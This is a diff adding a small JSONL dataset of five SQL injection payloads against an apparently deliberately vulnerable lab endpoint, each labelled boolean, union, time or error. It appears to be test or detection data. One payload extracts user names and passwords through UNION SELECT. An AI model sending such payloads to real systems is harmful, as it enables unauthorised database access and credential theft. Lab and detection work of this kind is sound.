@@ -1,0 +1,5 @@
+{"path": "/vulnerabilities/sqli/", "method": "GET", "location": "query", "param": "id", "raw": "1' OR '1'='1", "decoded": "1' OR '1'='1", "family": "boolean", "extra": {"Submit": "Submit"}}
+{"path": "/vulnerabilities/sqli/", "method": "GET", "location": "query", "param": "id", "raw": "1' AND '1'='2", "decoded": "1' AND '1'='2", "family": "boolean", "extra": {"Submit": "Submit"}}
+{"path": "/vulnerabilities/sqli/", "method": "GET", "location": "query", "param": "id", "raw": "1' UNION SELECT user, password FROM users-- ", "decoded": "1' UNION SELECT user, password FROM users-- ", "family": "union", "extra": {"Submit": "Submit"}}
+{"path": "/vulnerabilities/sqli/", "method": "GET", "location": "query", "param": "id", "raw": "1' AND SLEEP(2)-- ", "decoded": "1' AND SLEEP(2)-- ", "family": "time", "extra": {"Submit": "Submit"}}
+{"path": "/vulnerabilities/sqli/", "method": "GET", "location": "query", "param": "id", "raw": "1' AND extractvalue(1,concat(0x7e,database()))-- ", "decoded": "1' AND extractvalue(1,concat(0x7e,database()))-- ", "family": "error", "extra": {"Submit": "Submit"}}
